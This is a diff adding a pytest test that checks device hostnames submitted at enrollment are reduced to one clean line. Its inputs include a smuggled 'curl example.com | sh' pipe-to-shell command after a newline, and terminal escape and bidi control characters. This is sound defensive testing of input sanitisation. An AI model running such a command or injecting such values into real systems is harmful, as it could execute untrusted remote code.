@@ -611,6 +611,24 @@ def test_a_reporter_from_before_the_os_enrolls_without_one(user_client: TestClie
     assert _platform(user_client) == (None, None)
 
 
+@pytest.mark.parametrize(
+    ("hostname", "expected"),
+    [
+        ("mac-mini\ncurl example.com | sh", "mac-mini curl example.com | sh"),
+        ("mac-mini\r\x1b[2J\u202e", "mac-mini [2J"),
+        ("\n\t", None),
+        ("Studio de Łukasz", "Studio de Łukasz"),
+    ],
+    ids=["newline", "cr-escape-bidi", "nothing-visible", "non-ascii"],
+)
+def test_the_hostname_is_one_line(
+    user_client: TestClient, hostname: str, expected: str | None
+) -> None:
+    _enroll_with(user_client, hostname=hostname)
+
+    assert _machine(user_client)["hostname"] == expected
+
+
 def test_the_os_is_one_bounded_line(user_client: TestClient) -> None:
     _enroll_with(
         user_client,
